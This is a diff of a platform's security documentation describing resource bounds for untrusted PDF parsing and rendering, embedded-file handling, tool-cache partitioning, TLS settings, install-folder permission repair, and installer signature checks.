 | A JPEG's frame header disagreeing with its dictionary | The JPEG decoder sizes its raster from the frame header. The header must be found within the first 4 MiB, after one line feed at most, with only known segments before it (a stuffed `FF 00` or an unknown marker refuses the image), and must match the declared width and height and pass the same checks. The header is read without running the JPEG decoder, also behind another filter. A JPEG soft or stencil mask must have DCT as its only filter and is checked the same way, at full size, and JBIG2 or JPEG 2000 in a mask refuses the image. An inline JPEG is checked at full size, because PDFBox decodes it without subsampling | That image is refused |
 | CCITT decode buffers | Every CCITT stage of every stream — an image, its masks, a second CCITT filter in a chain — is checked as PDFBox decodes it: its buffer, sized from `/Columns` and the rows, must fit what the decode budget has left before the filter allocates it | The document is refused, as for any PDF over its budget |
 | Flate bomb inside an image | The decode budget counts the image's decoded bytes like any other stream's | The document is refused, as for any PDF over its budget |
-| Page and form content | A page's content is charged to the decode budget before it is parsed, including the unfiltered and single-Flate streams PDFBox reads past its counted filters. An unfiltered form is charged again on every draw | The document is refused, as for any PDF over its budget |
+| Page and form content | A page's content is charged to the decode budget before it is parsed, including the unfiltered and single-Flate streams PDFBox reads past its counted filters. An unfiltered form is charged again on every draw | A read of several pages as text and figures is made once more without the pages whose programs are too large together, under a fresh budget of the same size and in what is left of the same time; those pages are named. Otherwise, or when that exceeds the budget too, the document is refused, as for any PDF over its budget |
 | Form XObjects drawing each other | Followed 8 deep at most. A form that is already being drawn is not drawn again. Every operator counts against one cap per read (5,000,000), forms included however often they are drawn. The deadline is checked every 1,024 operators and on every form drawn. A form PDFBox cannot read is skipped | Past the depth or on a cycle the form is skipped. Past the cap the read stops and says it was cut. Past the deadline the document is refused |
 | Many images | At most 10,000 draws are recorded per read. An inline image keeps at most 1 MiB of its bytes, and a read keeps 16 MiB of inline images in all | Past the draw cap the read stops and says it was cut. Over the inline caps the draw is listed without its pixels |
 | Deep `q` nesting | `q` nests at most 64 deep within one page or form. Each form keeps its own count | A deeper `q` and the `Q` that closes it are ignored. That keeps the read bounded; positions inside such a file may be off |
@@ -1323,7 +1441,50 @@ Images are collected without decoding them. A collection keeps one small record 
 **Residual:**
 - A page or form made of millions of operands and no operator is held by PDFBox's parser as one list. Its size is bounded only by the decode budget charged for that content, as on the text path.
 - A progressive JPEG is decoded by the JDK's native decoder, which allocates its coefficient buffer at the full frame size, outside the Java heap and the budget. The pixel cap bounds that size to 40 MP.
+
+---
+
+## PDF Page Rendering
+
+With `documents.images.pageRender` or `documents.tables.image` set, EDDI renders pages, vector figures and ruled tables of a PDF as images ([document-handover.md](document-handover.md#rendered-pages-figures-and-tables)). Rendering is the one place EDDI **executes a page's drawing program**: every path, glyph, shading, form and annotation appearance the author wrote. A page of a few hundred compressed bytes can loop a form a billion times. So rendering (`PdfPageRenderer`, `DeadlinePageDrawer`, `RenderExecutor` and `RuledRegionFinder` in `modules/ingestion/extract`) is treated as untrusted work:
+
+| Risk | Bound | On exceeding it |
+|---|---|---|
+| A page that never finishes | Renders run on two dedicated daemon threads behind a queue of four, never on a conversation's thread. A read's renders get `eddi.documents.render.deadline-seconds` (30) from the moment a render thread takes them; one that waits a whole deadline for a thread is withdrawn as busy, never counted as a timeout. The drawer checks the deadline, an abandon flag and the thread's interrupt every 256 operators and glyphs and at every form | The page in progress stops at the drawer's next check and becomes a placeholder, the pages already rendered are kept, and a page that had nearly the whole deadline to itself is not drawn again (a manifest warning, per split configuration). Once four such pages are named and nothing of the document was ever drawn, only a page asked for by itself is still tried; past 20 such pages, or when opening the document takes the whole deadline, it is not rendered any more. A render that has not returned two seconds after its deadline — stuck inside one operator — is **abandoned**: the caller returns, sets the flag and interrupts the thread. A deadline reached between pages only leaves the rest as placeholders. A turn that can give the drawing less than the deadline gives no page up for good; such a page is left alone for half an hour, per instance, after two tries, one of them with a read to itself, or after three deadlines spent on it. After four different pages in a row without any drawing kept, only a page asked for by itself is still tried, for up to half an hour |
+| A render stuck inside one operator | The abandoned thread is held until the operator ends. With both threads held, the queue fills | A further read is refused at once with placeholders ("busy"); it never waits behind a stuck render |
+| Operators | 20,000,000 operators and glyphs per read, forms included however often they are drawn | That rendering is a placeholder |
+| Form nesting, `q` nesting | Forms 8 deep, never inside themselves; transparency groups and soft masks 4 deep; `q` 64 deep | Deeper forms, groups and masks are skipped; deeper `q`/`Q` pairs are ignored |
+| Images the page draws | Each image passes the same checks as an extracted image ([PDF Image Bounds](#pdf-image-bounds)) before PDFBox decodes it, at full size because the renderer does not subsample: declared pixels, masks, colour spaces, JPEG frame and JBIG2 segment headers, the decode budget. JPEG 2000 is not drawn | The image is left out of the rendering; the rest of the page is drawn |
+| The rendering's own raster | Its size is fixed before anything is allocated: `images.renderDpi`, at most `eddi.documents.render.max-dpi` (200), lowered until the longest edge is at most `images.maxEdgePx` and never above 2,048, and the pixels at most `eddi.documents.images.max-pixels`. One page raster is held at a time, plus at most four transparency-group or soft-mask rasters nested inside it (each at most the page raster's size: about 84 MB in all at 2,048 px), and a read's encoded renderings together at most 32 MB | Past 32 MB, the rest of the read's renderings are placeholders |
+| Decoded streams | The render opens its own copy of the document on the render thread, through the bounded loader, with a decode budget armed **on that thread** (the budget is per thread; the reader's would not see it). The reader's document is never touched by two threads | The rendering fails and becomes a placeholder |
+| Volume | At most `eddi.documents.render.max-pages-per-window` (30) renderings per read and `eddi.documents.render.max-pages-per-document` (300) stored per document; a rendering stored once is found again, not rendered again. A model without vision gets none | Placeholders |
+| Finding the regions | `RuledRegionFinder` walks the page's drawing operators without drawing: 5,000,000 operators per read, the read's deadline every 1,024, forms 8 deep, 4,000 path pieces per page, 4 regions of each kind per page. Type 3 glyphs are not followed | Past the piece cap a page gets no regions; past the operator cap later pages are not looked at |
+
+**Fonts.** The container image adds `fontconfig` and `liberation-mono-fonts` (with their dependencies `freetype`, `harfbuzz`, `graphite2`, `libpng`, `libbrotli`, `xml-common`), from the UBI 10 repositories. Without a working font system, a startup probe renders a test page, logs one WARN and rendering counts as `NEVER`.
+
+**Residual:**
+- A render stuck in native code (the JDK's image or colour libraries) holds its thread until it returns; the deadline frees the caller, not the thread. At most two threads can be held, after which rendering refuses work rather than queueing it.
+- The disable flag is kept in the manifest of one split configuration: an agent with another `split` block can cost one more timeout before its manifest records it too.
 - The JBIG2 plugin is an Image I/O plugin: the service loader registers its reader for the whole JVM. Within EDDI only PDFBox's `JBIG2Decode` filter asks for that format; any other library in the process that reads images through Image I/O would now find a JBIG2 reader too. The plugin keeps decoded page bitmaps in a process-wide cache of soft references, which the garbage collector empties under memory pressure.
+
+### Table detection
+
+Tables are found from the positions the text read produces and the strokes `RuledRegionFinder` already records, without drawing and without a second parser (`TableDetector`, `PageTables` in `modules/ingestion/extract`). The inputs are document data and are bounded like everything else read from a PDF: at most 30,000 glyphs kept per page (a page with more gets no tables), 1,000 rows, 64 columns and 20,000 cells per table (a grid with more is no table), 2,000 characters per cell, 100 tables per read; table text counts toward the read's character cap, and detection runs inside the text read's deadline. A fault in detection costs the page its tables, not the read. A table below `eddi.documents.tables.min-confidence` stays text, so a doubtful grid never reorders a document's content. Cell text is data: it is fenced as retrieved data in a message and comes behind the data header in `exportTable`'s result; CSV files written by `exportTable` defuse cells that a spreadsheet would run as formulas. A table file is a derived `TABLE` view of the PDF, counted against the PDF's per-source caps and its owner's quota, and readable only by whoever can read the PDF.
+
+## PDF Embedded Files
+
+A PDF can carry other files inside it: in its `EmbeddedFiles` name tree, or attached to a page by a file-attachment annotation. Such a file can be anything — an executable, an archive, another PDF with attachments of its own — and its name and declared type are whatever the author wrote. EDDI looks at embedded files only for an LLM task with `documents.audio.extract: true` ([document-handover.md → Embedded audio files](document-handover.md#embedded-audio-files)); otherwise none is enumerated.
+
+| Threat | Control | Outcome |
+|---|---|---|
+| Executable, archive or script disguised as audio (`setup.exe` renamed `song.mp3`, a declared subtype of `audio/mpeg`) | A file's type comes only from its own first bytes (`MimeValidator` signatures); the name and the declared subtype are ignored. Only `audio/*` by signature is read further or stored | Listed in the manifest with an unknown type; the collector reads only its first 64 KB, never stores it (the PDF pre-scan may still decode a Flate stream, within the decode budget, before the type is known), never offered for download |
+| Nested PDFs, archives | Never opened, expanded or recursed into | Listed only |
+| Flate bomb in an embedded file | First, the raw-byte pre-scan that every PDF read runs refuses a compressed stream that expands past the per-stream bound (64 MB), embedded files included. Below that, embedded streams are read by EDDI's own bounded reader, not PDFBox's (which decodes a whole stream into memory first): every byte produced is charged to the document's decode budget, and a read never asks for more than the per-stream bound, what the decode budget has left, or what the part's decode allowance has left. Audio is read after the part's text, so it only takes what the text left. Any encoding other than none or a single `FlateDecode` without a predictor is not read | Past 64 MB the document is refused, as for any PDF over its bounds; below it, a file that does not fit becomes a placeholder and the rest of the document is read |
+| Enumeration cost | At most `eddi.documents.embedded-files.max-enumerated` (50) files per read; name-tree nodes walked iteratively, each node once, at most 10,000 entries examined; at most 2,000 annotations per page; the read's deadline checked throughout | Past a cap the rest are not looked at, and the part says so |
+| Hostile names | A name is cleaned of control and format characters, stripped of any folder part, cut to 200 characters and never used as a path or as the stored file's name (`audio-<id>.<ext>`). Where it reaches a model it is fenced as document data, its brackets and quote marks replaced | Data, never instructions or a path |
+| Long or large audio | A file is taken only when its headers give a duration within `audio.maxDurationSeconds` (600); at most `audio.maxFiles` (10) per document; stored as derived `AUDIO` files under the PDF's derived-file caps and its owner's quota | A placeholder and an `attachments:errors` entry |
+
+**Residual:** a duration is read from the file's own headers, so a file may claim to be shorter than it is; what bounds it is its size (above). Sound annotations and Screen/RichMedia annotations are not read.
 
 ---
 
@@ -1354,6 +1515,9 @@ Tool Call ──▶ Rate Limiter ──▶ Cache Check ──▶ Execute Tool �
 - **Configuration:** `enableToolCaching` (default `true`), `toolCacheScopes` (per-tool overrides, keyed on the dispatch name or the built-in slug — dispatch name wins, same vocabulary as `toolRateLimits` and `toolPricing`), `defaultToolCacheScope` (task-level default, effectively `user`)
 - **Per-conversation tools are never cached:** a tool built per turn with that conversation's state (it is not a shared CDI bean — the attachment, dynamic-agent, artifact and user-memory tools) is neither read from nor written to the cache, whatever the scope, because its result depends on state that changes within a conversation
 - **Side-effecting sources are opt-in:** HTTP-call, MCP and A2A tools are cached only when named in `toolCacheScopes` — a cache hit skips the call, and for a write that means the write never happens. Keys also carry the tool's source and the agent id, so same-named tools of different agents never share an entry
+- **Personal credentials are never cached:** an HTTP call whose request carries a `${caller:…}` value, a `${context:…}` secret, a connection that is not `SERVICE` or a secret vaulted for the conversation's user runs every time, even when `toolCacheScopes` names it; `${vars:…}` and vault secrets are judged by what they hold
+- **Calls that read the conversation are never cached:** the same holds for an HTTP call with a `{properties.…}`, `{context.…}`, … anywhere in its request, because the key holds the call's parameters and not what the conversation held ([the rule](langchain.md#tool-cache-scoping))
+- **Shared discussions have their own partition:** while people other than its starter read a group discussion, the `u:` and `c:` tags end in `|discussion:<id>`, so entries from the starter's private chats or from before somebody joined are not read there
 - **Unparseable tokens fail safe:** a `toolCacheScopes` value that does not parse resolves to `user` and is logged at WARN — never to `defaultToolCacheScope`, so a typo in an override that was written to *narrow* one tool cannot promote it onto a `global` partition
 - **Behaviour:** A cached result is only ever served back inside its own partition. With the default `user` scope, one authenticated user's tool result is never returned to another. Set a tool to `global` only when its result depends purely on its arguments and never on who is asking — that is an explicit, per-tool opt-in to cross-user reuse
 - **Expiry:** Each entry expires on its own per-tool TTL, measured from the write (`datetime` 60s, `weather` 300s, `news` 600s, `websearch` 1800s, `webscraper` 1h, `pdfreader`, `dataformatter` and `textsummarizer` 24h, `calculator` 7 days, 300s for tools with no table entry — see `GET /llm/tools/cache/ttl/{toolName}`). The TTL is matched against the dispatch name first and the slug second, so `searchNews` gets the `news` entry rather than its tool's `websearch` entry. Size-based eviction (`tool-results` holds 10 000 entries) is the secondary bound. A stale or poisoned result cannot outlive its TTL
@@ -1386,7 +1550,7 @@ Tool Call ──▶ Rate Limiter ──▶ Cache Check ──▶ Execute Tool �
       "enforceBudget": true,
       "parameters": {
         "apiKey": "...",
-        "modelName": "gpt-4o",
+        "modelName": "gpt-6.2-sol",
         "systemMessage": "You are a helpful assistant."
       }
     }
@@ -1437,6 +1601,12 @@ if no TLS certificate is detected.
 Configure your reverse proxy to terminate TLS and forward traffic to EDDI
 on `localhost:7070`. This is the standard production pattern.
 
+**Offer hybrid post-quantum key exchange (`X25519MLKEM768`) and TLS 1.3 at the
+proxy.** It decides what every browser and API client gets, and traffic recorded
+today with a classical key exchange can be decrypted later. The proxy needs OpenSSL
+3.5 or later, or BoringSSL. How to set and verify it, and which certificates to
+present: [Cryptography → Operator guidance](cryptography.md#operator-guidance).
+
 **HSTS.** Once the public origin is https only, set
 `eddi.security.hsts.enabled=true` (`EDDI_SECURITY_HSTS_ENABLED`): every response then
 carries `Strict-Transport-Security: max-age=31536000` (`eddi.security.hsts.max-age`), so
@@ -1456,7 +1626,11 @@ quarkus.http.ssl-port=8443
 quarkus.http.insecure-requests=disabled
 ```
 
-For post-quantum key exchange (`X25519MLKEM768`) and what the JDK supports today, see [Cryptography → TLS key exchange](cryptography.md#tls-key-exchange).
+The groups the server offers are the JVM's defaults: with the production image's JDK a
+client that supports it negotiates `X25519MLKEM768`. A `jdk.tls.namedGroups` setting
+changes the list for the whole JVM, this server included. See
+[Cryptography → TLS key exchange](cryptography.md#tls-key-exchange) and
+[Operator guidance](cryptography.md#operator-guidance).
 
 ### Internal Traffic
 
@@ -1491,6 +1665,71 @@ For audited false positives, EDDI provides override files at the repository root
 
 Both files should be reviewed periodically to ensure suppressions remain valid.
 
+### Dependency Advisories Assessed and Not Overridden
+
+Advisories in a BOM-managed dependency that were analysed and found unreachable, so the
+version follows the Quarkus BOM. Record the reasoning here so it is not redone, and revisit
+it when the code path it depends on changes.
+
+- **MongoDB Java driver, JAVA-6267 / CVE-2026-141347** (class loading driven by a document's
+  discriminator in POJO decoding): assessed on 2026-12-16 as not reachable, and since then no
+  longer open, because `pom.xml` pins the whole driver to 5.16.0, which has the fix. Keep the
+  pin until the Quarkus BOM manages 5.16.0 or later. The assessment rested on EDDI registering
+  no `PojoCodecProvider` and using no `@BsonDiscriminator`.
+
+### Install Folder Permissions
+
+The install folder (`EDDI_DIR` / `-EddiDir`, by default `~/.eddi`) holds the `eddi` command and
+the compose files, and it is on your `PATH`. Whoever can write there can run programs as you, so
+both installers check it before they read or run anything from it:
+
+- **Windows** — only you, SYSTEM and Administrators may open the folder. A missing folder is
+  created that way. An existing install that is open to other accounts (every folder created
+  directly on a drive, such as `C:\eddi`, inherits change rights for all users) is repaired, with a
+  list of the files to look through. Your home folder is private already and stays as it is.
+- **Linux and macOS** — the folder must be yours and only you may write to it. It stays readable,
+  because the containers read the mounted files as other users.
+
+On Linux and macOS the installer also looks at the folders above it, along the path you gave and at
+the place its links lead to. It warns, and carries on, when one of them belongs to another account
+or can be changed by every account (a sticky folder such as `/tmp` is fine), because whoever
+controls it could put another folder in place of yours. It does not report a folder above that only
+a group can change; if yours has such a folder and you do not trust the group, use a folder in your
+home.
+
+The installer stops, with nothing changed, where repairing could be wrong: the folder or a file in
+it belongs to another account, the folder is a link, it is open to others and holds links or files
+that are not from EDDI, or a folder above it can be renamed by other accounts. The message names the
+command to run or another folder to use.
+
+`eddi update` does not do this check. **Repair an install made with an earlier installer** with the
+current installer's repair mode. It changes permissions only: no setting, no download, and EDDI may
+be stopped or running.
+
+```powershell
+.\install.ps1 -RepairPermissions -EddiDir C:\eddi
+```
+
+```bash
+EDDI_DIR=/opt/eddi bash install.sh --repair-permissions
+```
+
+Without `-EddiDir` / `EDDI_DIR` it repairs `~/.eddi`. It ends with an error when the folder is not
+fully protected afterwards. Do not run the whole installer again just for this: on a stopped install
+it asks for (or, unattended, takes from its options and defaults) the database, sign-in and
+monitoring again instead of keeping the earlier choices.
+
+By hand, on Windows (`whoami /user` prints your SID). The first command removes rules that name other
+accounts, which `/grant:r` alone would keep:
+
+```powershell
+icacls C:\eddi /reset
+icacls C:\eddi /inheritance:r /grant:r "*<your SID>:(OI)(CI)F" "*S-1-5-18:(OI)(CI)F" "*S-1-5-32-544:(OI)(CI)F"
+icacls C:\eddi\* /reset /T
+```
+
+On Linux and macOS: `chmod -R go-w <folder>`.
+
 ### Installer Downloads
 
 `install.sh` and `install.ps1` fetch the compose files, the Keycloak realm and login
@@ -1500,7 +1739,9 @@ theme, and the monitoring configuration from `raw.githubusercontent.com` at a gi
 the ref is a release tag the installers check every downloaded file against it and refuse
 one whose hash differs. A ref without the asset (`main`, a branch, a release published
 before it existed) still installs, with a warning that only TLS vouches for the files; an
-unlisted file is warned about, not refused. The installers do not verify themselves —
+unlisted file is warned about, not refused. Files of the same name lying beside the installer
+are not used, and the installer says so; `--local` / `-Local`, or `EDDI_LOCAL_FILES=true` for
+an offline install, takes them instead, unchecked. The installers do not verify themselves —
 fetch `install.sh` from a release tag rather than `main` for a pinned install; the release
 job lists `install.sh` in the `SHA256SUMS` too, so `shasum -a 256 install.sh` can be compared
 with it. `eddi update` runs the same verification: the bash CLI carries its own copy of the
@@ -1556,8 +1797,13 @@ newest stable release instead of `main`, and stops before creating anything when
 lookup fails (`--eddi-branch=main` installs `main` on purpose); on the VM it downloads `install.sh` to a file and, for a release tag, compares
 it with that release's `SHA256SUMS` before running it as root. A mismatch stops it, and a
 release whose `SHA256SUMS` cannot be downloaded or does not list `install.sh` stops it too
-(fail closed; reboot the VM to retry a failed download). For an old release that never
-listed `install.sh`, opt in explicitly when provisioning:
+(fail closed; reboot the VM to retry a failed download). The VM also installs a pinned
+`cosign` and checks that the list carries the signature of the EDDI release workflow at that
+tag (releases from 6.6.0 on are signed; an older one is used with a warning). A VM that starts from a
+branch or an older release gets `cosign` too, so that a later `eddi update` can check signatures; if
+it cannot be installed there, the log warns and the next boot tries again. For an old release that never
+listed `install.sh`, opt in explicitly when provisioning (this never skips the signature of a release
+from 6.6.0 on):
 `EDDI_ALLOW_UNVERIFIED_INSTALLER=true ./gcp/provision-vm.sh create …` — the VM then logs a
 warning and runs the installer with TLS as the only check, as it always does for a ref that
 is not a release. It also validates
